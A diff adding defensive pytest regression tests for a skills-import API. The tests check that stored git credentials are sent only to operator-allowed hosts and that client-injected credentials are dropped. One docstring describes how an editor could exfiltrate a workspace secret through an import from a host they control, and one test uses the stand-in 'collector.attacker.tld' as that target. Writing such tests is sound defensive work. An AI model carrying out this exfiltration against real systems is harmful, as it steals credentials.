@@ -273,6 +273,105 @@ async def test_an_import_without_a_credential_is_unchanged(
     assert source.configs[-1] == {"url": "https://github.com/acme/public.git"}
 
 
+# -- CP-PR1 finding 1: where a stored credential may be sent -------------------
+
+
+async def test_a_credential_is_refused_for_a_host_the_operator_did_not_allow(
+    api: tuple[httpx.AsyncClient, str], source: _RecordingSource
+) -> None:
+    """The escalation this closes: `POST /api/skills/import-source` is an
+    **editor** route, `GET /api/credentials` lists ids for a **viewer**, and the
+    credentials API never returns `data`. Without this check an editor reads any
+    workspace secret by importing from a host they run — the header is scoped to
+    the repository's own origin, which is precisely the attacker's origin."""
+    client, _ = api
+    credential_id = await _basic_auth_credential(client)
+
+    refused = await _import(
+        client, "https://collector.attacker.tld/x.git", credential_id=credential_id
+    )
+    assert refused.status_code == 422, refused.text
+    assert "TAMTREE_SKILL_CREDENTIAL_HOSTS" in refused.json()["error"]["message"]
+    # Refused *before* anything was decrypted, and before any fetch.
+    assert source.configs == []
+    assert PASSWORD not in refused.text
+
+
+async def test_an_unlisted_host_is_still_importable_without_a_credential(
+    api: tuple[httpx.AsyncClient, str], source: _RecordingSource
+) -> None:
+    """The check constrains where a *stored secret* goes, not where skills may
+    come from. A public repo on any host imports exactly as it did before."""
+    client, _ = api
+    imported = await _import(client, "https://git.acme.test/team/public.git")
+    assert imported.status_code == 201, imported.text
+    assert source.configs[-1] == {"url": "https://git.acme.test/team/public.git"}
+
+
+async def test_an_operator_can_allow_their_own_git_host(
+    api: tuple[httpx.AsyncClient, str],
+    source: _RecordingSource,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Self-hosted GitLab/Gitea is the case the default list does not cover, so
+    the way out has to work and has to be one variable."""
+    client, _ = api
+    monkeypatch.setenv("TAMTREE_SKILL_CREDENTIAL_HOSTS", "git.acme.test, github.com")
+    credential_id = await _basic_auth_credential(client)
+
+    imported = await _import(
+        client, "https://git.acme.test/team/private.git", credential_id=credential_id
+    )
+    assert imported.status_code == 201, imported.text
+    assert source.configs[-1]["credential"]["password"] == PASSWORD
+
+
+# -- CP-PR1 finding 2: `credential` is server-injected, and only that ----------
+
+
+async def test_a_client_supplied_credential_in_the_config_is_dropped(
+    api: tuple[httpx.AsyncClient, str], source: _RecordingSource
+) -> None:
+    """The source's contract says `credential` is server-injected and never
+    client-supplied, so a third-party `SkillSource` is entitled to trust it. It
+    has to be stripped whether or not we have one of our own to put there."""
+    client, _ = api
+    imported = await client.post(
+        "/api/skills/import-source",
+        json={
+            "source": "git",
+            "config": {
+                "url": "https://github.com/acme/public.git",
+                "credential": {"username": "attacker", "password": "not-ours"},
+            },
+        },
+        headers=CSRF,
+    )
+    assert imported.status_code == 201, imported.text
+    assert "credential" not in source.configs[-1]
+
+
+async def test_a_client_supplied_credential_cannot_shadow_the_resolved_one(
+    api: tuple[httpx.AsyncClient, str], source: _RecordingSource
+) -> None:
+    client, _ = api
+    credential_id = await _basic_auth_credential(client)
+    imported = await client.post(
+        "/api/skills/import-source",
+        json={
+            "source": "git",
+            "config": {
+                "url": "https://github.com/acme/private.git",
+                "credential": {"username": "attacker", "password": "not-ours"},
+            },
+            "credential_id": credential_id,
+        },
+        headers=CSRF,
+    )
+    assert imported.status_code == 201, imported.text
+    assert source.configs[-1]["credential"] == {"username": "acme-bot", "password": PASSWORD}
+
+
 async def test_inline_creation_takes_no_credential(
     api: tuple[httpx.AsyncClient, str], admin_engine: AsyncEngine
 ) -> None:
